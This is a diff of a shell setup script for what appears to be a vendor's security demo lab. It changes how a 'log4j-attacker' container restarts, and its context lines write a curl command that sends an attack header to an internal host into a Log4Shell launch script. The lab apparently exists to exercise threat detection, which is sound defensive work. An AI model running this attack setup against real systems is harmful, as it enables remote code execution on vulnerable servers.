@@ -27,7 +27,7 @@ ATTACK_COMMAND="curl 10.1.1.100:8080 -H '${ATTACK_URL}'"
 sudo echo "${ATTACK_COMMAND}" >> /tmp/scripts/launch_log4j_attack.sh
 
 # Downloading and Running the Attack App Server Demo App
-sudo docker container run -itd --rm --name att-svr -p 8888:8888 -p 1389:1389 us-central1-docker.pkg.dev/panw-utd-public-cloud/utd-public-images/utd-cnsp/log4j-attacker:1.0
+sudo docker container run -itd  --restart always --name att-svr -p 8888:8888 -p 1389:1389 us-central1-docker.pkg.dev/panw-utd-public-cloud/utd-public-images/utd-cnsp/log4j-attacker:1.0
 
 cat << EOH > /tmp/scripts/launch_windows_executable.sh
 echo -e "\nInline ML - Windows Executables Test File Detection...\n"
